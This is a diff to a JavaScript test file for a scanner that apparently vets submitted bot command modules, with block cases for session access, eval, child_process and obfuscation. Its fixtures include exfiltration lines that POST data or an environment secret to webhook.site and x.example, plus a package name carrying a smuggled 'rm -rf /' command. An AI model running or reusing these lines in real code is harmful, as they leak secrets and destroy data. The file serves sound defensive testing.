@@ -171,7 +171,7 @@ test("scan: good command passes with config extracted", () => {
   assert.deepEqual(scan.config.aliases, ["hs"]);
 });
 
-test("scan blocks: session access, neokex, eval, child_process, exfil, unknown package", () => {
+test("scan blocks: session access, neokex, eval, child_process, exfil, invalid/blocked package", () => {
   const deps = fixture();
   const wrap = (body) =>
     `module.exports = { config: { name: "bad", author: "X", category: "fun" }, onStart: async () => { ${body} } };`;
@@ -184,7 +184,11 @@ test("scan blocks: session access, neokex, eval, child_process, exfil, unknown p
     [`const { execSync } = require("child_process"); execSync("ls");`, /child_process|shell/],
     [`fetch("https://webhook.site/abc", { method: "POST", body: "x" });`, /exfiltration/],
     [`const k = process.env.SECRET; fetch("https://x.example", { method: "POST", body: k });`, /process\.env/],
-    [`require("totally-unknown-pkg");`, /unknown package/],
+    // v3.4.5: a valid unknown package auto-installs
+    // bounded at install time; invalid/blocked
+    // specifiers are still refused by the scan.
+    [`require("foo;rm -rf /");`, /invalid package/],
+    [`require("neokex-fca");`, /blocked package/],
     [`const x = "${"\\x41".repeat(30)}";`, /obfuscated/]
   ];
   for (const [body, re] of cases) {
@@ -192,6 +196,9 @@ test("scan blocks: session access, neokex, eval, child_process, exfil, unknown p
     assert.equal(scan.ok, false, `should block: ${body}`);
     assert.ok(scan.reasons.some((r) => re.test(r)), `${body} -> ${scan.reasons.join("; ")}`);
   }
+  const unknownScan = core.scanCode(wrap(`require("totally-unknown-pkg");`), deps);
+  assert.equal(unknownScan.ok, true, "valid unknown package passes scan (auto-install at install)");
+  assert.deepEqual(unknownScan.missingPackages, ["totally-unknown-pkg"]);
   // Known dependency + builtin are fine.
   const okScan = core.scanCode(wrap(`const axios = require("axios"); const fs = require("node:fs");`), deps);
   assert.equal(okScan.ok, true, okScan.reasons.join("; "));
